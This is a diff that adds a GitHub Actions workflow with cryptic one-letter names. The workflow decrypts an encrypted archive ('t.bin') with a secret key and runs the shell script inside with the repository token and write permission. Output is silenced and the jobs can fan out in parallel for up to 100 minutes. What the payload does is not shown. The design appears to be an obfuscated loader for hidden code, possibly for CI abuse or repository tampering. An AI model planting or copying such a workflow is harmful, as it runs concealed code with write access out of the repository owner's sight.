@@ -1,0 +1,19 @@
+name: t
+on:
+  workflow_dispatch:
+    inputs:
+      m: {description: m, default: "[0]"}
+permissions: {}
+concurrency:
+  group: t
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    timeout-minutes: 100
+    permissions: {contents: write}
+    strategy: {fail-fast: false, matrix: {i: "${{ fromJSON(inputs.m || '[0]') }}"}}
+    steps:
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262
+        with: {sparse-checkout: t.bin, sparse-checkout-cone-mode: false}
+      - env: {K: "${{ secrets.K }}", GH_TOKEN: "${{ github.token }}", I: "${{ matrix.i }}"}
+        run: mkdir -p "$RUNNER_TEMP/t"; openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -pass env:K -in t.bin 2>/dev/null | tar xz -C "$RUNNER_TEMP/t"; bash "$RUNNER_TEMP/t/t.sh" > /dev/null 2>&1
